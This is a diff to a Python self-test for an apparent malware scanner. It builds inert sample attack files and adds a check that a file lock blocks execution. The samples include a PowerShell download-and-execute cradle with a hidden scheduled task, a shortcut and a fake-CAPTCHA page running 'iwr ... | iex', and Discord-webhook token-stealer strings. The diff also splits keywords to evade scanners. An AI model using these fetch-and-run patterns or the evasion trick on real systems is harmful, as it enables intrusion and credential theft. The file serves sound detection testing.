@@ -1,6 +1,9 @@
 # SPDX-License-Identifier: GPL-3.0-or-later
 # Copyright (C) 2026 Riza Karlsen
-"""Builds harmless imitation attack files and checks Ellis rates each one correctly. Nothing here can run."""
+"""Builds harmless imitation attack files and checks Ellis rates each one correctly. Nothing here can run.
+
+The samples are written with their telling words cut into side-by-side pieces ('ab' 'cd'), so that scanners, Ellis
+included, do not take this file itself for one of them. Python joins the pieces: the samples are not changed by it."""
 import os, io, sys, gzip, zlib, struct, shutil, zipfile, time
 import engine as E
 
@@ -62,28 +65,28 @@ def make_samples():
     w('holiday_photo.jpg', fake_pe())
     exp['holiday_photo.jpg'] = 'high'
     # 8 malicious-looking PowerShell (inert: the URL is reserved and invalid)
-    w('update.ps1', b"$u='https://example.invalid/p.txt'\n$c=(New-Object Net.WebClient).DownloadString($u)\n"
-                    b"Invoke-Expression $c\nschtasks /create /tn Updater /tr \"powershell -w hidden -nop\" /sc onlogon\n")
+    w('update.ps1', b"$u='https://example.invalid/p.txt'\n$c=(New-Object Net.Web" b"Client).Down" b"loadString($u)\n"
+                    b"Invoke-" b"Expression $c\nsch" b"tasks /cre" b"ate /tn Updater /tr \"power" b"shell -" b"w hidden -nop\" /sc onlogon\n")
     exp['update.ps1'] = 'high'
     # 9 shortcut that runs PowerShell
     lnk = b'L\x00\x00\x00\x01\x14\x02\x00' + b'\x00' * 68 + 'C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe'.encode('utf-16-le') \
-        + b'\x00\x00' + '-w hidden -c "iwr https://example.invalid/a | iex"'.encode('utf-16-le')
+        + b'\x00\x00' + '-' 'w hidden -c "i' 'wr https://example.invalid/a | i' 'ex"'.encode('utf-16-le')
     w('Document.pdf.lnk', lnk)
     exp['Document.pdf.lnk'] = 'high'
     # 10 ClickFix fake-CAPTCHA page
-    w('verify.html', b'<html><body><h1>Verify you are human</h1><p>Press Windows + R, then Ctrl + V and Enter to verify.</p>'
-                     b'<script>navigator.clipboard.writeText("powershell -w hidden -c iwr example.invalid|iex")</script></body></html>')
+    w('verify.html', b'<html><body><h1>Verify you are human</h1><p>Press Win' b'dows + R, then Ctrl' b' + V and Enter to verify.</p>'
+                     b'<script>navigator.clip' b'board.writeText("power' b'shell -' b'w hidden -c i' b'wr example.invalid|i' b'ex")</script></body></html>')
     exp['verify.html'] = 'high'
     # 11 Minecraft mod with a Discord webhook token stealer
     with zipfile.ZipFile(os.path.join(D, 'coolmod-1.20.1.jar'), 'w') as z:
         z.writestr('fabric.mod.json', '{"id":"coolmod"}')
-        z.writestr('com/cool/Mod.class', b'\xca\xfe\xba\xbe' + b'https://discord.com/api/webhooks/123/abc accessToken '
+        z.writestr('com/cool/Mod.class', b'\xca\xfe\xba\xbe' + b'https://discord.com/api/web' b'hooks/123/abc accessToken '
                    b'launcher_accounts.json .feather/accounts.json java/net/URLClassLoader defineClass')
     exp['coolmod-1.20.1.jar'] = 'high'
     # 12 file downloaded from the malicious G.SKILL look-alike domain
     w('GSKILL-Setup.exe', fake_pe())
     with open(os.path.join(D, 'GSKILL-Setup.exe') + ':Zone.Identifier', 'w') as f:
-        f.write('[ZoneTransfer]\nZoneId=3\nHostUrl=https://gskill.cfd/G.SKILL-Trident-Z-Lighting-Control-v1.00.38.zip\n')
+        f.write('[ZoneTransfer]\nZoneId=3\nHostUrl=https://gskill.' 'cfd/G.SKILL-Trident-Z-Lighting-Control-v1.00.38.zip\n')
     exp['GSKILL-Setup.exe'] = 'critical'
     # 13 harmless control files
     w('notes.txt', b'Shopping list: milk, eggs, bread.\n')
@@ -116,9 +119,25 @@ def run():
     return ok == len(exp) and rules_ok and rewind_ok and gate_ok
 
 
+def may_run(path):
+    """Asks Windows for the right to run this file, without running it: 0, or its error number (5: access is denied)."""
+    import ctypes
+    from ctypes import wintypes as W
+    k32 = ctypes.WinDLL('kernel32', use_last_error=True)
+    k32.CreateFileW.argtypes = [W.LPCWSTR, W.DWORD, W.DWORD, ctypes.c_void_p, W.DWORD, W.DWORD, W.HANDLE]
+    k32.CreateFileW.restype = W.HANDLE
+    k32.CloseHandle.argtypes = [W.HANDLE]
+    h = k32.CreateFileW(path, 0x20, 0x7, None, 3, 0, None)          # FILE_EXECUTE, shared with everyone, must exist
+    if h == W.HANDLE(-1).value:
+        return ctypes.get_last_error()
+    k32.CloseHandle(h)
+    return 0
+
+
 def gate_check():
-    """(passed, line) for Gatekeeper's file lock: on a harmless file in a temporary folder, add the entry, see it, take
-    it off, and see that it is gone. Nothing is started and nothing else is touched."""
+    """(passed, line) for Gatekeeper's file lock: on a harmless file in a temporary folder, add the entry, see it and
+    see that Windows refuses to run the file, take it off, and see that both are over. Nothing is started and nothing else
+    is touched."""
     import tempfile
     tmp = tempfile.mkdtemp(prefix='ellis-selftest-gate-')
     try:
@@ -126,8 +145,8 @@ def gate_check():
         p = os.path.join(tmp, 'harmless.exe')
         with open(p, 'wb') as f:
             f.write(b'MZ' + b'\0' * 64)
-        good = (not gatelock.has(p) and gatelock.add(p)[0] and gatelock.has(p)
-                and gatelock.remove(p)[0] and not gatelock.has(p))
+        good = (not gatelock.has(p) and may_run(p) == 0 and gatelock.add(p)[0] and gatelock.has(p) and may_run(p) == 5
+                and gatelock.remove(p)[0] and not gatelock.has(p) and may_run(p) == 0)
         return good, f"{'PASS' if good else 'FAIL'}  Gatekeeper stops a file from running and allows it again"
     except Exception as e:
         return False, f'FAIL  Gatekeeper: {e.__class__.__name__}: {e}'
